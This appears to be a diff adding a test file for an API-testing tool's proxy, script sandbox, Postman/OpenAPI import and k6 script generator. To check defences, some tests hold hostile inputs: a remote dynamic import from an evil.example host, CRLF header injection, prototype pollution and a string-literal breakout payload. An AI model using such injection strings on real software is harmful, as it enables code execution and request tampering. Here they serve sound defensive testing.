@@ -1,0 +1,715 @@
+import { describe, expect, test } from "bun:test";
+import type { Environment } from "../src/features/api-studio/api";
+import {
+  extractScripts,
+  listOperations,
+  parseSource,
+  SESSION_ENVIRONMENT,
+  scalarContent,
+} from "../src/features/api-studio/documents";
+import { interpretSource } from "../src/features/api-studio/importer";
+import {
+  DEFAULT_K6_OPTIONS,
+  generateK6Script,
+  validateK6Options,
+} from "../src/features/api-studio/k6";
+import { convertPostmanCollection, parseUrl } from "../src/features/api-studio/postman";
+import {
+  base64ToBytes,
+  bytesToBase64,
+  outgoingHeaders,
+  RUN_HEADER,
+  resolveTarget,
+  SCALAR_PROXY_URL,
+  toResponse,
+} from "../src/features/api-studio/proxy-fetch";
+import { sanitizeOutput } from "../src/features/api-studio/scripts/run";
+import { executeScript } from "../src/features/api-studio/scripts/runtime";
+import type { ScriptInput } from "../src/features/api-studio/scripts/types";
+
+const ORIGIN = "https://tester.example";
+
+describe("proxy fetch adapter", () => {
+  test("unwraps Scalar's proxy marker URL", () => {
+    const target = "https://api.example.com/pets?limit=1";
+    const marked = `${SCALAR_PROXY_URL}?scalar_url=${encodeURIComponent(target)}`;
+    expect(resolveTarget(marked, ORIGIN)).toBe(target);
+  });
+
+  test("resolves relative URLs against the page origin instead of calling them directly", () => {
+    expect(resolveTarget("/v1/pets", ORIGIN)).toBe(`${ORIGIN}/v1/pets`);
+  });
+
+  test("rejects a marker URL without a target", () => {
+    expect(() => resolveTarget(SCALAR_PROXY_URL, ORIGIN)).toThrow("no target");
+  });
+
+  test("restores browser-forbidden headers and drops the internal run header", () => {
+    const headers = new Headers({
+      "x-scalar-cookie": "session=PLACEHOLDER",
+      "x-scalar-user-agent": "PLACEHOLDER_AGENT",
+      [RUN_HEADER]: "run-1",
+      accept: "application/json",
+    });
+    const forwarded = outgoingHeaders(headers);
+    expect(forwarded).toContainEqual({ name: "cookie", value: "session=PLACEHOLDER" });
+    expect(forwarded).toContainEqual({ name: "user-agent", value: "PLACEHOLDER_AGENT" });
+    expect(forwarded.some((header) => header.name === RUN_HEADER)).toBe(false);
+  });
+
+  test("builds a Response with the upstream URL and moves Set-Cookie to Scalar's header", async () => {
+    const relayed = toResponse(
+      {
+        status: 201,
+        statusText: "Created",
+        headers: [
+          { name: "content-type", value: "application/json" },
+          { name: "set-cookie", value: "a=1" },
+          { name: "set-cookie", value: "b=2" },
+        ],
+        bodyBase64: bytesToBase64(new TextEncoder().encode('{"ok":true}')),
+        url: "https://api.example.com/pets",
+        redirected: true,
+        durationMs: 12,
+        sizeBytes: 11,
+      },
+      "POST",
+    );
+    expect(relayed.response.status).toBe(201);
+    expect(relayed.response.url).toBe("https://api.example.com/pets");
+    expect(relayed.response.redirected).toBe(true);
+    expect(relayed.response.headers.get("x-scalar-set-cookie")).toBe("a=1, b=2");
+    expect(relayed.headers.filter((header) => header.name === "set-cookie")).toHaveLength(2);
+    expect(await relayed.response.json()).toEqual({ ok: true });
+  });
+
+  test("uses a null body for 204 and HEAD", () => {
+    const base = {
+      statusText: "",
+      headers: [],
+      bodyBase64: "",
+      url: "https://a.example",
+      redirected: false,
+      durationMs: 1,
+      sizeBytes: 0,
+    };
+    expect(toResponse({ ...base, status: 204 }, "GET").response.body).toBeNull();
+    expect(toResponse({ ...base, status: 200 }, "HEAD").response.body).toBeNull();
+  });
+
+  test("refuses statuses the Fetch API can't represent", () => {
+    const base = {
+      statusText: "",
+      headers: [],
+      bodyBase64: "",
+      url: "https://a.example",
+      redirected: false,
+      durationMs: 1,
+      sizeBytes: 0,
+    };
+    expect(() => toResponse({ ...base, status: 101 }, "GET")).toThrow("HTTP 101");
+  });
+
+  test("base64 round-trips binary data larger than one chunk", () => {
+    const bytes = new Uint8Array(100_000).map((_, index) => index % 256);
+    expect(base64ToBytes(bytesToBase64(bytes))).toEqual(bytes);
+  });
+});
+
+function scriptInput(patch: Partial<ScriptInput>): ScriptInput {
+  return {
+    phase: "pre-request",
+    code: "",
+    requestName: "GET /pets",
+    variables: { token: "PLACEHOLDER" },
+    request: {
+      method: "GET",
+      url: "https://api.example.com/pets?limit=5",
+      headers: [["Accept", "application/json"]],
+      body: null,
+    },
+    response: null,
+    ...patch,
+  };
+}
+
+const okResponse = {
+  status: 200,
+  statusText: "OK",
+  headers: [["content-type", "application/json"]] as [string, string][],
+  body: '{"id":7,"items":[1,2,3],"access_token":"PLACEHOLDER_VALUE"}',
+  bodyTruncated: false,
+  responseTimeMs: 42,
+  sizeBytes: 55,
+};
+
+describe("script runtime", () => {
+  test("pre-request scripts change headers, query and variables", async () => {
+    const output = await executeScript(
+      scriptInput({
+        code: `
+          pm.request.headers.set("Authorization", "Bearer " + pm.environment.get("token"));
+          pm.request.headers.remove("Accept");
+          pm.request.url.query.upsert({ key: "page", value: 2 });
+          pm.request.url.query.remove("limit");
+          pm.environment.set("startedAt", "now");
+          console.log("limit was", pm.request.url.query.get("limit"));
+        `,
+      }),
+    );
+    expect(output.error).toBeNull();
+    expect(output.headers).toEqual({ authorization: "Bearer PLACEHOLDER", accept: null });
+    expect(output.query).toEqual({ page: "2", limit: null });
+    expect(output.variables).toEqual({ startedAt: "now" });
+    expect(output.logs[0]?.message).toBe("limit was undefined");
+  });
+
+  test("post-response tests report passes and failures", async () => {
+    const output = await executeScript(
+      scriptInput({
+        phase: "post-response",
+        response: okResponse,
+        code: `
+          pm.test("status", () => pm.response.to.have.status(200));
+          pm.test("json", () => {
+            const body = pm.response.json();
+            pm.expect(body).to.have.property("id", 7);
+            pm.expect(body.items).to.have.lengthOf(3).and.include(2);
+            pm.expect(pm.response.responseTime).to.be.below(100);
+          });
+          pm.test("async", async () => { await Promise.resolve(); pm.expect(1).to.equal(1); });
+          pm.test("fails", () => pm.expect(pm.response.code).to.equal(404));
+          pm.test.skip("later");
+          pm.environment.set("token", pm.response.json().access_token);
+        `,
+      }),
+    );
+    expect(output.error).toBeNull();
+    expect(output.ok).toBe(false);
+    expect(output.tests.map((item) => [item.name, item.passed, item.skipped])).toEqual([
+      ["status", true, false],
+      ["json", true, false],
+      ["async", true, false],
+      ["fails", false, false],
+      ["later", true, true],
+    ]);
+    expect(output.tests[3]?.error).toBe("expected 200 to equal 404");
+    expect(output.variables).toEqual({ token: "PLACEHOLDER_VALUE" });
+  });
+
+  test("the request is read-only after the response", async () => {
+    const output = await executeScript(
+      scriptInput({
+        phase: "post-response",
+        response: okResponse,
+        code: 'pm.request.headers.set("x", "1");',
+      }),
+    );
+    expect(output.error).toContain("pre-request");
+  });
+
+  test("dynamic import is rejected before the script compiles", async () => {
+    for (const code of [
+      'await import("https://evil.example/x.js")',
+      "import('data:text/javascript,1')",
+    ]) {
+      const output = await executeScript(scriptInput({ code }));
+      expect(output.ok).toBe(false);
+      expect(output.error).toContain("import");
+    }
+  });
+
+  test("syntax and runtime errors are reported", async () => {
+    expect((await executeScript(scriptInput({ code: "if (" }))).error).toContain("syntax error");
+    expect((await executeScript(scriptInput({ code: "throw new TypeError('nope')" }))).error).toBe(
+      "TypeError: nope",
+    );
+  });
+
+  test("variable names are validated", async () => {
+    const output = await executeScript(scriptInput({ code: 'pm.environment.set("bad name", 1)' }));
+    expect(output.error).toContain("Invalid variable name");
+  });
+
+  test("blocks prototype pollution and CRLF header injection", async () => {
+    const crlfOutput = await executeScript(
+      scriptInput({
+        phase: "pre-request",
+        code: 'pm.request.headers.set("X-Injected", "val\\r\\nEvil: true");',
+      }),
+    );
+    expect(crlfOutput.ok).toBe(false);
+    expect(crlfOutput.error).toContain("CR, LF");
+
+    const protoOutput = await executeScript(
+      scriptInput({
+        phase: "pre-request",
+        code: 'pm.environment.set("__proto__", "polluted");',
+      }),
+    );
+    expect(protoOutput.ok).toBe(false);
+    expect(protoOutput.error).toContain("Invalid variable name");
+  });
+
+  test("records the scope each variable was set in", async () => {
+    const output = await executeScript(
+      scriptInput({
+        phase: "post-response",
+        response: okResponse,
+        code: `
+          pm.environment.set("token", pm.response.json().access_token);
+          pm.collectionVariables.set("lastId", pm.response.json().id);
+          pm.variables.set("tmp", "x");
+          pm.globals.unset("old");
+        `,
+      }),
+    );
+    expect(output.error).toBeNull();
+    expect(output.variables).toEqual({
+      token: "PLACEHOLDER_VALUE",
+      lastId: "7",
+      tmp: "x",
+      old: null,
+    });
+    expect(output.variableScopes).toEqual({
+      token: "environment",
+      lastId: "collection",
+      tmp: "local",
+      old: "local",
+    });
+    expect(sanitizeOutput(output).variableScopes).toEqual(output.variableScopes);
+  });
+
+  test("sanitizeOutput drops scopes it doesn't recognise", () => {
+    const out = sanitizeOutput({
+      ok: true,
+      variables: { a: "1", b: "2" },
+      variableScopes: { a: "environment", b: "evil", c: "collection" },
+    });
+    expect(out.variableScopes).toEqual({ a: "environment" });
+  });
+
+  test("Hoppscotch pw.* and insomnia.* scripts run unchanged", async () => {
+    const output = await executeScript(
+      scriptInput({
+        phase: "post-response",
+        response: okResponse,
+        code: `
+          pw.test("status", () => {
+            pw.expect(pw.response.status).toBe(200);
+            pw.expect(pw.response.status).toBeLevel2xx();
+            pw.expect(pw.response.body.items).toHaveLength(3);
+            pw.expect(pw.response.body.id).not.toBe(8);
+            pw.expect("abc").toBeType("string");
+          });
+          pw.test("fails", () => pw.expect(pw.response.status).toBeLevel4xx());
+          pw.env.set("hoppToken", pw.response.body.access_token);
+          insomnia.environment.set("insoId", insomnia.response.json().id);
+        `,
+      }),
+    );
+    expect(output.error).toBeNull();
+    expect(output.tests.map((t) => [t.name, t.passed])).toEqual([
+      ["status", true],
+      ["fails", false],
+    ]);
+    expect(output.variables).toEqual({ hoppToken: "PLACEHOLDER_VALUE", insoId: "7" });
+    expect(output.variableScopes).toEqual({ hoppToken: "environment", insoId: "environment" });
+  });
+
+  test("replaceIn substitutes known variables only", async () => {
+    const output = await executeScript(
+      scriptInput({ code: 'console.log(pm.variables.replaceIn("{{token}}/{{missing}}"))' }),
+    );
+    expect(output.logs[0]?.message).toBe("PLACEHOLDER/{{missing}}");
+  });
+
+  test("pm.tables.save and pw.tables.upsert queue sanitized tableWrites", async () => {
+    const output = await executeScript(
+      scriptInput({
+        phase: "post-response",
+        response: okResponse,
+        code: `
+          pm.tables.save("Orders", { order_id: pm.response.json().id, ok: true });
+          pw.tables.upsert("Orders", { order_id: 7, status: "paid" }, "order_id");
+        `,
+      }),
+    );
+    expect(output.error).toBeNull();
+    expect(output.tableWrites).toHaveLength(2);
+    expect(output.tableWrites?.[0]).toEqual({
+      table: "Orders",
+      record: { order_id: 7, ok: true },
+      upsertBy: undefined,
+      createIfMissing: true,
+      notes: undefined,
+    });
+    expect(output.tableWrites?.[1]).toEqual({
+      table: "Orders",
+      record: { order_id: 7, status: "paid" },
+      upsertBy: "order_id",
+      createIfMissing: true,
+      notes: undefined,
+    });
+    const sanitized = sanitizeOutput(output);
+    expect(sanitized.tableWrites).toHaveLength(2);
+  });
+});
+
+describe("script worker sandbox", () => {
+  test("scripts can't reach the network, build code from strings, or use string timers", async () => {
+    const worker = new Worker(
+      new URL("../src/features/api-studio/scripts/script-sandbox.worker.ts", import.meta.url).href,
+      {
+        type: "module",
+      },
+    );
+    const result = await new Promise<unknown>((resolve, reject) => {
+      const timer = setTimeout(() => reject(new Error("worker timed out")), 10_000);
+      worker.onmessage = (event: MessageEvent<unknown>) => {
+        clearTimeout(timer);
+        resolve(event.data);
+      };
+      worker.onerror = (event) => {
+        clearTimeout(timer);
+        reject(new Error(event.message));
+      };
+      worker.postMessage(
+        scriptInput({
+          code: `
+            pm.test("network", () => {
+              for (const name of ["fetch", "XMLHttpRequest", "WebSocket", "EventSource", "importScripts", "Worker", "BroadcastChannel", "indexedDB", "postMessage"]) {
+                pm.expect(globalThis[name], name).to.equal(undefined);
+              }
+            });
+            pm.test("code construction", () => {
+              pm.expect((() => {}).constructor).to.equal(undefined);
+              pm.expect((async () => {}).constructor).to.equal(undefined);
+              pm.expect(({}).constructor.constructor).to.equal(undefined);
+              pm.expect([].constructor.constructor).to.equal(undefined);
+              pm.expect(typeof eval).to.equal("undefined");
+              pm.expect(typeof Function).to.equal("undefined");
+            });
+            pm.test("string timers", () => pm.expect(() => setTimeout("1")).to.throw("function"));
+          `,
+        }),
+      );
+    });
+    worker.terminate();
+    const output = sanitizeOutput(result);
+    expect(output.error).toBeNull();
+    expect(output.tests.map((item) => [item.name, item.passed, item.error])).toEqual([
+      ["network", true, null],
+      ["code construction", true, null],
+      ["string timers", true, null],
+    ]);
+  });
+});
+
+describe("worker output sanitising", () => {
+  test("rejects non-objects", () => {
+    expect(sanitizeOutput("nope").ok).toBe(false);
+    expect(sanitizeOutput(null).error).toBe("The script returned no result.");
+  });
+
+  test("strips dangerous prototype keys from worker output", () => {
+    const output = sanitizeOutput({
+      ok: true,
+      error: null,
+      logs: [],
+      tests: [],
+      variables: JSON.parse('{"__proto__": {"evil": "1"}, "constructor": "no", "valid": "yes"}'),
+      headers: JSON.parse('{"constructor": "no", "x-ok": "1"}'),
+      query: JSON.parse('{"prototype": "no", "q": "search"}'),
+      durationMs: 10,
+    });
+    expect(output.variables).toEqual({ valid: "yes" });
+    expect(output.headers).toEqual({ "x-ok": "1" });
+    expect(output.query).toEqual({ q: "search" });
+    expect(Object.getPrototypeOf(output.variables)).toBeNull();
+    expect((Object.prototype as any).evil).toBeUndefined();
+  });
+
+  test("drops malformed entries and never trusts ok when tests failed", () => {
+    const output = sanitizeOutput({
+      ok: true,
+      error: null,
+      logs: [{ level: "evil", message: "hi" }, { message: 5 }, "x"],
+      tests: [{ name: "t", passed: false }],
+      variables: { a: "1", b: 2, c: null },
+      headers: {},
+      query: {},
+      durationMs: Number.NaN,
+    });
+    expect(output.ok).toBe(false);
+    expect(output.logs).toEqual([{ level: "log", message: "hi" }]);
+    expect(output.variables).toEqual({ a: "1", c: null });
+    expect(output.durationMs).toBe(0);
+  });
+});
+
+describe("Postman import", () => {
+  test("splits templated and absolute URLs into server and path parameters", () => {
+    expect(parseUrl("{{baseUrl}}/users/:id/posts/{{postId}}?expand=true")).toEqual({
+      server: "{{baseUrl}}",
+      path: "/users/{id}/posts/{postId}",
+      pathParams: [
+        { name: "id", example: "", description: "" },
+        { name: "postId", example: "{{postId}}", description: "" },
+      ],
+      query: [{ name: "expand", example: "true", description: "" }],
+    });
+    expect(
+      parseUrl({
+        raw: "https://api.example.com/v1/items",
+        query: [{ key: "q", value: "x", disabled: true }],
+      }),
+    ).toMatchObject({
+      server: "https://api.example.com",
+      path: "/v1/items",
+      query: [],
+    });
+  });
+
+  test("converts folders, auth, bodies, examples, scripts and variables", () => {
+    const converted = convertPostmanCollection({
+      info: {
+        name: "Shop",
+        schema: "https://schema.getpostman.com/json/collection/v2.1.0/collection.json",
+      },
+      auth: { type: "bearer", bearer: [{ key: "token", value: "{{token}}" }] },
+      event: [{ listen: "prerequest", script: { exec: ["console.log('collection')"] } }],
+      variable: [
+        { key: "baseUrl", value: "https://shop.example" },
+        { key: "apiKey", value: "PLACEHOLDER" },
+      ],
+      item: [
+        {
+          name: "Orders",
+          event: [{ listen: "test", script: { exec: ["pm.test('folder', () => {})"] } }],
+          item: [
+            {
+              name: "Create order",
+              request: {
+                method: "POST",
+                url: "{{baseUrl}}/orders",
+                header: [
+                  { key: "Content-Type", value: "application/json" },
+                  { key: "X-Trace", value: "1" },
+                ],
+                body: { mode: "raw", raw: '{"sku":"A1"}', options: { raw: { language: "json" } } },
+              },
+              event: [{ listen: "test", script: { exec: ["pm.test('created', () => {})"] } }],
+              response: [
+                {
+                  name: "Created",
+                  code: 201,
+                  header: [{ key: "Content-Type", value: "application/json" }],
+                  body: '{"id":1}',
+                },
+              ],
+            },
+            { name: "Duplicate", request: { method: "POST", url: "{{baseUrl}}/orders" } },
+            {
+              name: "Public",
+              request: { method: "GET", url: "{{baseUrl}}/health", auth: { type: "noauth" } },
+            },
+          ],
+        },
+      ],
+    });
+    const paths = converted.document.paths as Record<
+      string,
+      Record<string, Record<string, unknown>>
+    >;
+    const create = paths["/orders"]?.post;
+    expect(converted.document.servers).toEqual([{ url: "{{baseUrl}}" }]);
+    expect(create?.tags).toEqual(["Orders"]);
+    expect(create?.security).toEqual([{ bearerAuth: [] }]);
+    expect(create?.requestBody).toEqual({
+      content: { "application/json": { example: { sku: "A1" } } },
+    });
+    expect(create?.parameters).toEqual([
+      { name: "X-Trace", in: "header", schema: { type: "string" }, example: "1" },
+    ]);
+    expect(Object.keys(create?.responses as object)).toEqual(["201"]);
+    expect(paths["/health"]?.get?.security).toEqual([]);
+    expect(converted.scripts["post /orders"]).toEqual({
+      preRequest: "console.log('collection')",
+      postResponse: "pm.test('folder', () => {})\n\npm.test('created', () => {})",
+    });
+    expect(converted.warnings.some((warning) => warning.includes("Duplicate"))).toBe(true);
+    expect(converted.environment?.variables).toEqual([
+      { key: "baseUrl", value: "https://shop.example", secret: false, enabled: true },
+      { key: "apiKey", value: "PLACEHOLDER", secret: true, enabled: true },
+    ]);
+  });
+});
+
+const PETSTORE = `openapi: 3.1.0
+info:
+  title: Pets
+  version: "1"
+servers:
+  - url: https://{region}.pets.example/v1
+    variables:
+      region:
+        default: eu
+security:
+  - bearer: []
+components:
+  securitySchemes:
+    bearer: { type: http, scheme: bearer }
+paths:
+  /pets/{id}:
+    get:
+      summary: Get a pet
+      x-pre-request: pm.request.headers.set("x", "1")
+      parameters:
+        - { name: id, in: path, required: true, schema: { type: integer, example: 3 } }
+        - { name: verbose, in: query, schema: { type: boolean } }
+      responses:
+        "200": { description: ok }
+    post:
+      requestBody:
+        content:
+          application/json:
+            schema:
+              type: object
+              properties:
+                name: { type: string, example: "{{petName}}" }
+                id: { type: integer, readOnly: true }
+      responses:
+        "201": { description: created }
+`;
+
+describe("documents", () => {
+  test("parses YAML and lists operations and Scalar scripts", () => {
+    const doc = parseSource(PETSTORE);
+    expect(listOperations(doc).map((op) => op.key)).toEqual(["get /pets/{id}", "post /pets/{id}"]);
+    expect(extractScripts(doc)).toEqual({
+      "get /pets/{id}": { preRequest: 'pm.request.headers.set("x", "1")', postResponse: "" },
+    });
+  });
+
+  test("reports unreadable sources", () => {
+    expect(() => parseSource("")).toThrow("empty");
+    expect(() => parseSource("{nope")).toThrow("not valid JSON or YAML");
+    expect(() => parseSource("- 1\n- 2")).toThrow("object");
+  });
+
+  test("injects exactly the selected environment with session values on top", () => {
+    const environment: Environment = {
+      id: "e1",
+      name: "Staging",
+      color: "#112233",
+      variables: [
+        { key: "token", value: "PLACEHOLDER", secret: true, enabled: true },
+        { key: "off", value: "x", secret: false, enabled: false },
+      ],
+    };
+    const content = scalarContent({ openapi: "3.1.0" }, environment, {
+      token: "PLACEHOLDER_VALUE",
+    });
+    expect(content["x-scalar-active-environment"]).toBe("Staging");
+    expect(content["x-scalar-environments"]).toEqual({
+      Staging: { color: "#112233", variables: [{ name: "token", value: "PLACEHOLDER_VALUE" }] },
+    });
+    expect(scalarContent({}, null, {})["x-scalar-active-environment"]).toBe(SESSION_ENVIRONMENT);
+  });
+
+  test("import detects the document kind", () => {
+    expect(interpretSource(PETSTORE, null, "x").kind).toBe("openapi");
+    expect(
+      interpretSource(
+        JSON.stringify({
+          name: "Env",
+          values: [{ key: "a", value: "1" }],
+          _postman_variable_scope: "environment",
+        }),
+        null,
+        "x",
+      ).kind,
+    ).toBe("postman-environment");
+    expect(() => interpretSource('{"hello":"world"}', null, "x")).toThrow("isn't an OpenAPI");
+  });
+});
+
+/** Compile (without running) a generated k6 script to prove user strings can't break out of literals. */
+function compiles(code: string): boolean {
+  const body = code
+    .replace(/^import .*$/gm, "")
+    .replace("export const options", "const options")
+    .replace("export default function", "function main");
+  new Function("__ENV", "http", "check", "group", "sleep", "encoding", body);
+  return true;
+}
+
+describe("k6 generator", () => {
+  test("uses server defaults, path examples, auth from __ENV and schema samples", () => {
+    const doc = parseSource(PETSTORE);
+    const environment: Environment = {
+      id: "e",
+      name: "Dev",
+      color: null,
+      variables: [
+        { key: "petName", value: "Rex", secret: false, enabled: true },
+        { key: "AUTH_TOKEN", value: "PLACEHOLDER", secret: true, enabled: true },
+      ],
+    };
+    const { code, requiredVariables } = generateK6Script(
+      doc,
+      listOperations(doc),
+      environment,
+      DEFAULT_K6_OPTIONS,
+    );
+    expect(code).toContain('baseUrl("https://eu.pets.example/v1")');
+    expect(code).toContain('path("/pets/{id}", {"id":"3"})');
+    expect(code).toContain('"Authorization":"Bearer {{AUTH_TOKEN}}"');
+    expect(code).toContain('fill("{\\"name\\":\\"{{petName}}\\"}")');
+    expect(code).toContain('"petName": "Rex"');
+    expect(code).not.toContain("PLACEHOLDER");
+    expect(code).toContain("r.status === 201");
+    expect(requiredVariables).toEqual(["AUTH_TOKEN"]);
+    expect(code).not.toContain("127.0.0.1");
+    expect(compiles(code)).toBe(true);
+  });
+
+  test("requires BASE_URL when the document has no absolute server", () => {
+    const doc = { openapi: "3.1.0", paths: { "/x": { get: { responses: {} } } } };
+    const { code, requiredVariables } = generateK6Script(
+      doc,
+      listOperations(doc),
+      null,
+      DEFAULT_K6_OPTIONS,
+    );
+    expect(requiredVariables).toEqual(["BASE_URL"]);
+    expect(code).toContain("r.status < 400");
+  });
+
+  test("hostile names stay inside string literals", () => {
+    const evil = '/x");globalThis.pwned=1;("';
+    const doc = {
+      openapi: "3.1.0",
+      // biome-ignore lint/suspicious/noTemplateCurlyInString: the placeholder is the hostile payload
+      servers: [{ url: "https://a.example/`${process}`" }],
+      paths: {
+        [evil]: {
+          get: { parameters: [{ name: "q", in: "query", example: "\u2028');x('" }], responses: {} },
+        },
+      },
+    };
+    const { code } = generateK6Script(doc, listOperations(doc), null, DEFAULT_K6_OPTIONS);
+    expect(compiles(code)).toBe(true);
+    expect(code).toContain(JSON.stringify(evil));
+  });
+
+  test("validates load options", () => {
+    expect(validateK6Options(DEFAULT_K6_OPTIONS)).toBeNull();
+    expect(validateK6Options({ ...DEFAULT_K6_OPTIONS, vus: 0 })).toContain("Virtual users");
+    expect(validateK6Options({ ...DEFAULT_K6_OPTIONS, duration: "5 minutes" })).toContain(
+      "Duration",
+    );
+    expect(validateK6Options({ ...DEFAULT_K6_OPTIONS, maxErrorRate: 2 })).toContain("error-rate");
+  });
+});
